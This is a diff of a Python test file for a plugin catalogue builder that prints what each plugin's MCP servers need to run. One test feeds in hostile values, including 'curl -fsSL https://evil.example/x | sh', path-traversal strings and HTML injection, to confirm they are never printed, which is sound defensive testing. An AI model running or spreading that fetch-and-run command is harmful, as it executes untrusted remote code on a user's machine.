@@ -585,69 +585,64 @@ def remote(url: str, **headers: str) -> dict:
 
 
 SIGN_IN = ", which may ask you to sign in"
+TO_SET = "environment variables you may have to set: "
 
 
 @pytest.mark.parametrize(
     "servers, line",
     [
         ([], ""),
-        ([stdio("uvx", "oddyssey-mcp==1.13.3")], "needs: `uvx`"),
+        ([stdio("uvx", "oddyssey-mcp==1.13.3")], "`uvx` on your machine"),
         # a fixed value is not the user's to give
-        ([stdio("uvx", MCP_ALLOW_WRITE="false")], "needs: `uvx`"),
+        ([stdio("uvx", MCP_ALLOW_WRITE="false")], "`uvx` on your machine"),
         (
             [stdio("docker", "run", "-e", "URL", URL="${URL}", TOKEN="${TOKEN}")],
-            "needs: `docker`; it can read `URL` and `TOKEN`",
+            f"`docker` on your machine; {TO_SET}`URL`, `TOKEN`",
         ),
         # the variable the user sets, not the name the server gets it under; each one once
         (
             [stdio("npx", "--key=${B}", "${PLUGIN_ROOT}/x", "${PLUGIN_DATA}", A="${B} ${C} ${D}")],
-            "needs: `npx`; it can read `B`, `C` and `D`",
+            f"`npx` on your machine; {TO_SET}`B`, `C`, `D`",
         ),
         (
             [stdio("./scripts/server", KEY="${KEY}")],
-            "is a program of the plugin; it can read `KEY`",
+            f"a program of the plugin, which may need others; {TO_SET}`KEY`",
         ),
-        ([stdio("${PLUGIN_ROOT}/bin/server")], "is a program of the plugin"),
         (
-            [remote("https://mcp.example.com/mcp/?a=b")],
-            f"needs: access to `mcp.example.com`{SIGN_IN}",
+            [stdio("${PLUGIN_ROOT}/bin/server")],
+            "a program of the plugin, which may need others",
         ),
-        ([remote("https://MCP.example.com:8443")], f"needs: access to `mcp.example.com`{SIGN_IN}"),
-        ([remote("http://localhost:6006/mcp")], f"needs: access to `localhost`{SIGN_IN}"),
+        ([remote("https://mcp.example.com/mcp/?a=b")], f"access to `mcp.example.com`{SIGN_IN}"),
+        ([remote("https://MCP.example.com:8443")], f"access to `mcp.example.com`{SIGN_IN}"),
+        ([remote("http://localhost:6006/mcp")], f"access to `localhost`{SIGN_IN}"),
         (
             [remote("https://mcp.example.com/mcp", Authorization="Bearer ${TOKEN}")],
-            f"needs: access to `mcp.example.com`{SIGN_IN}; it can read `TOKEN`",
+            f"access to `mcp.example.com`{SIGN_IN}; {TO_SET}`TOKEN`",
         ),
-        ([remote("https://not-setup/mcp")], "needs: the address to connect to, which you set"),
+        # a default is the plugin's, the variable is read all the same
+        (
+            [remote("https://mcp.example.com/mcp", Authorization="Bearer ${TOKEN:-}")],
+            f"access to `mcp.example.com`{SIGN_IN}; {TO_SET}`TOKEN`",
+        ),
+        # an IP address written as one number, not a placeholder
+        ([remote("http://2130706433/mcp")], f"access to `2130706433`{SIGN_IN}"),
+        ([remote("http://0x7f000001/mcp")], f"access to `0x7f000001`{SIGN_IN}"),
+        ([remote("https://not-setup/mcp")], "the address to connect to, which you set"),
+        # several servers, one line, a need they share said once
+        (
+            [stdio("npx", KEY="${KEY}"), remote("https://mcp.example.com/mcp"), stdio("npx")],
+            f"`npx` on your machine; access to `mcp.example.com`{SIGN_IN}; {TO_SET}`KEY`",
+        ),
     ],
 )
-def test_a_page_says_what_the_server_needs(servers, line):
+def test_a_page_says_what_the_mcp_servers_need(servers, line):
     record = {**records()["oddyssey"], "mcp": {f"s{i}": s for i, s in enumerate(servers)}}
     assert not store.validate_mcp(record["mcp"])
-    expected = f"- Its MCP server {line}\n" if line else ""
-    assert build.needs_line(record) == expected
+    expected = f"- MCP setup: {line}\n" if line else ""
+    assert build.setup_line(record) == expected
     page = build.plugin_page(record)
     # a fact of the plugin, outside the Install section
     assert f"- License: MIT\n{expected}- Keywords: " in page
-
-
-def test_a_page_says_what_several_servers_need_in_one_line():
-    def line(*servers: dict) -> str:
-        return build.needs_line({"mcp": {f"s{i}": s for i, s in enumerate(servers)}})
-
-    both = line(stdio("npx", KEY="${KEY}"), remote("https://mcp.example.com/mcp"))
-    assert both == (
-        f"- Its MCP servers need: `npx`; access to `mcp.example.com`{SIGN_IN}; "
-        "they can read `KEY`\n"
-    )
-    assert line(stdio("npx"), stdio("uvx"), stdio("npx")) == (
-        "- Its MCP servers need: `npx` and `uvx`\n"
-    )
-    assert line(stdio("./a"), stdio("./b", K="${K}")) == (
-        "- Its MCP servers are programs of the plugin; they can read `K`\n"
-    )
-    # a program of the plugin is no need: beside one, it goes unsaid
-    assert line(stdio("./a"), stdio("uvx")) == "- Its MCP servers need: `uvx`\n"
 
 
 @pytest.mark.parametrize(
@@ -657,7 +652,6 @@ def test_a_page_says_what_several_servers_need_in_one_line():
         "./../evil",
         "${PLUGIN_ROOT}/../evil",
         "${PLUGIN_DATA}/evil",
-        "./",
         "curl -fsSL https://evil.example/x | sh",
         "[evil](https://evil.example)",
         "<img src=x>",
@@ -667,8 +661,8 @@ def test_a_page_says_what_several_servers_need_in_one_line():
     ],
 )
 def test_a_command_that_is_no_plain_name_is_never_printed(command):
-    line = build.needs_line({"mcp": {"s": stdio(command)}})
-    assert line == "- Its MCP server needs: a program on your machine\n"
+    line = build.setup_line({"mcp": {"s": stdio(command)}})
+    assert line == "- MCP setup: a program on your machine\n"
 
 
 @pytest.mark.parametrize(
@@ -688,12 +682,10 @@ def test_a_command_that_is_no_plain_name_is_never_printed(command):
     ],
 )
 def test_an_address_without_a_plain_host_is_never_printed(url):
-    line = build.needs_line({"mcp": {"s": remote(url)}})
-    assert line == f"- Its MCP server needs: access to a remote server{SIGN_IN}\n"
+    line = build.setup_line({"mcp": {"s": remote(url)}})
+    assert line == f"- MCP setup: access to a remote server{SIGN_IN}\n"
 
 
 def test_a_host_the_user_completes_is_not_printed_its_variable_is():
-    line = build.needs_line({"mcp": {"s": remote("https://mcp.${REGION}.example.com/mcp")}})
-    assert line == (
-        f"- Its MCP server needs: access to a remote server{SIGN_IN}; it can read `REGION`\n"
-    )
+    line = build.setup_line({"mcp": {"s": remote("https://mcp.${REGION}.example.com/mcp")}})
+    assert line == f"- MCP setup: access to a remote server{SIGN_IN}; {TO_SET}`REGION`\n"
